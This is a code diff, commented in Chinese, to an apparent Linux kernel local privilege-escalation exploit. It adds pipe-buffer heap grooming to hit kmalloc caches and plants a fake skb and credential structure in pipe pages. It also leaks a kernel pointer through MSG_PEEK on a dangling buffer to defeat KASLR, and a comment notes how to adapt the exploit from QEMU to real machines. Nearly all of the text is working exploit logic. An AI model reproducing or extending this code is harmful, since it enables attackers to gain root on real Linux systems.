@@ -71,6 +71,8 @@
 int  g_aux_tx = -1;
 int  g_aux_rx = -1;
 uint64_t g_kaslr_slide = 0;
+uint64_t g_leak_pipe_page = 0;
+int  g_leak_pipes_alive = 0;
 
 static uint64_t now_ns(void)
 {
@@ -305,6 +307,10 @@ static int create_pipes_only(void)
         g_pipes[i][0] = g_pipes[i][1] = -1;
         if (pipe(g_pipes[i]) != 0)
             break;
+        /* 立即缩到 1 槽（40B → kmalloc-64）：默认 16 槽 bufs 是 kmalloc-1024，
+         * 若留到后面 resize 时释放，会把 B head（kmalloc-1024）压在
+         * freelist 底部，land 阶段 key spray 就打不中它。 */
+        fcntl(g_pipes[i][1], F_SETPIPE_SZ, 4096);
         made++;
     }
     g_pipes_made = made;
@@ -319,6 +325,9 @@ static int resize_and_fill_pipes(void)
     if (!payload)
         return -1;
     memset(payload, 'Q', LEAK_PIPE_FILL);
+    /* 在第一页 UAR_FAKE_PAGE_OFF 处预埋 fake skb+cred（land 路径 B）。
+     * QEMU 以 nokaslr 运行（slide=0）；真机需二段放置（leak 后再填）。 */
+    uar_build_fake_cred(payload + UAR_FAKE_PAGE_OFF, 0);
     for (unsigned i = 0; i < g_pipes_made; i++) {
         if (fcntl(g_pipes[i][1], F_SETPIPE_SZ, LEAK_PIPE_SZ) != (int)LEAK_PIPE_SZ)
             continue;
@@ -356,6 +365,14 @@ static void retire_pipes(void)
     g_pipes_made = 0;
 }
 
+void uar_leak_retire_pipes(void)
+{
+    if (g_leak_pipes_alive) {
+        retire_pipes();
+        g_leak_pipes_alive = 0;
+    }
+}
+
 /* 扫 MSG_PEEK 载荷全部 qword，找 anon_pipe_buf_ops 运行时地址 */
 static int scan_leak_payload(int fd, uint64_t *candidate)
 {
@@ -376,13 +393,16 @@ static int scan_leak_payload(int fd, uint64_t *candidate)
     }
     words = (unsigned)(n / 8);
     {
-        uint64_t w0, w1, w2;
-        memcpy(&w0, data, 8);
-        memcpy(&w1, data + 8, 8);
-        memcpy(&w2, data + 16, 8);
-        UAR_LOG("peek n=%zd words[0..2]=%#llx %#llx %#llx", n,
-                (unsigned long long)w0, (unsigned long long)w1,
-                (unsigned long long)w2);
+        uint64_t w[8] = {0};
+        for (unsigned k = 0; k < 8 && k < words; k++)
+            memcpy(&w[k], data + k * 8, 8);
+        memcpy(&g_leak_pipe_page, data, 8); /* pipe_buffer[0].page */
+        UAR_LOG("peek n=%zd words[0..7]=%#llx %#llx %#llx %#llx %#llx %#llx %#llx %#llx",
+                n,
+                (unsigned long long)w[0], (unsigned long long)w[1],
+                (unsigned long long)w[2], (unsigned long long)w[3],
+                (unsigned long long)w[4], (unsigned long long)w[5],
+                (unsigned long long)w[6], (unsigned long long)w[7]);
     }
     for (unsigned i = 0; i < words; i++) {
         uint64_t p;
@@ -517,13 +537,15 @@ int uar_leak_kaslr(void)
         return -1;
     }
 
-    /* MSG_PEEK 读悬挂 B：frag page offset 0 → pipe_buffer[0].ops */
+    /* MSG_PEEK 读悬挂 B：frag page offset 0 → pipe_buffer[0].ops。
+     * 成功后不 retire pipes：fake cred 寄居在 pipe 数据页（UAR_FAKE_PAGE_OFF）。 */
     err = scan_leak_payload(g_aux_rx, &candidate);
-    retire_pipes();
     if (err) {
+        retire_pipes();
         UAR_LOG("MSG_PEEK 扫描失败: %d", err);
         return -1;
     }
+    g_leak_pipes_alive = 1;
     g_kaslr_slide = candidate - UAR_SYM_ANON_PIPE_BUF_OPS;
     g_state.kimage_text_base = UAR_IMAGE_BASE + g_kaslr_slide;
     g_state.sock_def_readable = candidate;
